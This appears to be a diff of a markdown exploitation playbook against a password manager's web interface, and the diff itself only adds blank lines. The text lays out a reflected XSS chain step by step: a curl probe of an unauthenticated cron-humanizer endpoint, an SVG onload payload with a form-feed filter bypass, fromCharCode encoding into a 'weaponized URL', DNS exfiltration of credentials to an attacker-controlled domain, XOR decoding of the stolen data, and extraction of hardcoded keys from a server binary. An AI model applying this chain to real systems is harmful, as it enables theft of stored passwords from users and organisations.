@@ -14,6 +14,7 @@ Password manager web interfaces expose utility endpoints (cron humanizers) refle
 ## Exploitation Methodology
 
 1. **Locate unauth reflective endpoint.**
+
    ```bash
    curl "https://target.example.com:10001/framework/cron/action/humanize?cronString=0+0+1+/test+*+SAT+*"
    # Confirm "test" appears in HTML response body
@@ -22,11 +23,13 @@ Password manager web interfaces expose utility endpoints (cron humanizers) refle
 2. **ID payload constraints** — spaces = field separators; quotes break cron; use `%0C` (form feed) or `String.fromCharCode`.
 
 3. **Craft XSS trigger** — SVG `onload` w/ newline-encoded whitespace bypass:
+
    ```
    0+0+1+/<svg%0Conload=print()>+*+SAT+*
    ```
 
 4. **Encode payload w/ String.fromCharCode:**
+
    ```python
    payload = "your_javascript_here"
    encoded = ",".join(str(ord(c)) for c in payload)
@@ -34,6 +37,7 @@ Password manager web interfaces expose utility endpoints (cron humanizers) refle
    ```
 
 5. **Assemble weaponized URL:**
+
    ```
    https://target.example.com:10001/framework/cron/action/humanize?cronString=0+0+1+/<svg%0Conload=eval(String.fromCharCode(<ENCODED>))>+*+SAT+*
    ```
@@ -43,6 +47,7 @@ Password manager web interfaces expose utility endpoints (cron humanizers) refle
 7. **Collect exfiltrated DNS queries** at controlled domain (`LEAK.NET`).
 
 8. **Decode credentials** — XOR each hex w/ key `'T'` (`0x54`):
+
    ```python
    def xor_decode(hex_str, key='T'):
        raw = bytes.fromhex(hex_str)
@@ -51,6 +56,7 @@ Password manager web interfaces expose utility endpoints (cron humanizers) refle
    ```
 
 9. **(Post-exploit) Extract hardcoded crypto keys from server binary:**
+
    ```bash
    # Decompile configuration DLL:
    # Look for DbConfigurationStore class with hardcoded byte array:
